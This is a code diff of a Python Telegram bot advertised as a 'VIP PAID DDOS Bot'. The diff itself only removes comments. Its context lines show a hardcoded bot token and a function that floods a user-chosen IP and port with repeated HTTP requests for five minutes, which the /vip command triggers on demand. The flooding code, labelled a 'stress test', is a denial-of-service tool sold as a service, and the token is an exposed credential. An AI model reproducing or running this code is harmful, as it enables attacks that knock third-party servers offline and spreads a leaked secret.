@@ -4,14 +4,8 @@ import time
 from telegram import Update
 from telegram.ext import ApplicationBuilder, CommandHandler, ContextTypes
 
-# ------------------------------
-# Hardcoded BOT TOKEN
-# ------------------------------
 BOT_TOKEN = "7705812086:AAGgjhnLY5nbv5-QseaE04Kzjs5L1RfKCIY"
 
-# ------------------------------
-# /start command
-# ------------------------------
 async def start(update: Update, context: ContextTypes.DEFAULT_TYPE):
     await update.message.reply_text(
         "💥🔥 *VIP PAID DDOS Bot* 🔥💥\n\n"
@@ -22,13 +16,10 @@ async def start(update: Update, context: ContextTypes.DEFAULT_TYPE):
         parse_mode="Markdown"
     )
 
-# ------------------------------
-# Stress test function
-# ------------------------------
 def vip_test(ip, port):
     payload = b"GET / HTTP/1.1\r\nHost: localhost\r\nUser-Agent: VIPStressTester\r\nConnection: keep-alive\r\n\r\n"
     start_time = time.time()
-    while time.time() - start_time < 300:  # 5 minutes
+    while time.time() - start_time < 300:
         try:
             s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
             s.settimeout(2)
@@ -38,9 +29,6 @@ def vip_test(ip, port):
         except:
             pass
 
-# ------------------------------
-# /vip command
-# ------------------------------
 async def vip(update: Update, context: ContextTypes.DEFAULT_TYPE):
     try:
         ip = context.args[0]
@@ -66,9 +54,6 @@ async def vip(update: Update, context: ContextTypes.DEFAULT_TYPE):
         parse_mode="Markdown"
     )
 
-# ------------------------------
-# Main
-# ------------------------------
 if __name__ == "__main__":
     app = ApplicationBuilder().token(BOT_TOKEN).build()
     app.add_handler(CommandHandler("start", start))
